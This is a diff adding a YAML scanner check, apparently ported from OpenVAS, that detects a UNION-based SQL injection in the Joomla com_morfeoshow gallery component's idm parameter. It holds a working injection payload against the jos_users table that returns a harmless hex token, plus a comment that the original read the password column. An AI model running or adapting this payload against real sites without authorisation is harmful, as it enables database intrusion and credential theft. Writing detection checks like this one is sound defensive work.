@@ -1,0 +1,98 @@
+# Joomla! com_morfeoshow idm parameter UNION SQL injection (no CVE)
+#
+# The gallery view of com_morfeoshow pastes the idm parameter into a 21-column query, so
+# "1015 and 1=0 union select 1,2,<expr>,4,...,21 from jos_users" puts attacker-chosen text into the page.
+#
+# Detection (QoD 75), per Joomla! location (web root, /joomla):
+#   1. Control: the view with the plain idm=1015 must answer without the marker.
+#   2. The same view with the UNION (column 3 = the hex-encoded random token, from the standard jos_users table) must
+#      hold the decoded token. The token travels only as hex digits, so a page that echoes the URL cannot contain
+#      it. Nothing is read from the user table. Read-only.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_joomla_morfeoshow_sql_inj_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.902389), which concatenates the password column; improvement: random token, no
+# credential read, no-injection control.
+uid: 1c515c04-b756-4ea2-be2e-4b41dd055dd1
+name: "Joomla! com_morfeoshow idm parameter SQL injection"
+description: |
+  The com_morfeoshow gallery component for Joomla! builds an SQL query from the idm parameter without sanitising
+  it. Under the web root and /joomla, this check first requests the gallery view with a plain idm, then with an idm
+  that appends a UNION SELECT returning a random token written as hex digits. The finding is reported when the page
+  contains the decoded token, which can only come from the database evaluating the injected UNION; the plain
+  request must not contain it. The requests only read.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [joomla, php, mysql, sqli, union, com_morfeoshow]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.exploit-db.com/search?q=com_morfeoshow"
+  # OpenVAS/Greenbone NASL 2011/gb_joomla_morfeoshow_sql_inj_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "nc" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/joomla"]
+      var: adir
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_morfeoshow&task=view&gallery=1&Itemid=114&idm=1015"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/index.php?option=com_morfeoshow&task=view&gallery=1&Itemid=114&idm=1015+and+1=0+union+select+1,2,concat(0x{{g.hex}}),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21+from+jos_users+--+"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      let c = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: inj.status > 0 && inj.status < 500 && stridx(b, g.tok) >= 0 && stridx(c, g.tok) < 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! com_morfeoshow idm parameter SQL injection"
+        description: "The gallery view of com_morfeoshow printed the token returned by an injected UNION SELECT (sent only as hex digits), while the same view with a plain idm did not: the idm value reaches an SQL query unsanitised."
+        remediation: "Remove or update the com_morfeoshow component; if no fixed release exists, uninstall it."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/index.php?option=com_morfeoshow with idm=1015 and 1=0 union select ... returned the decoded token {{g.tok}}; the plain idm did not"
+      stop: true
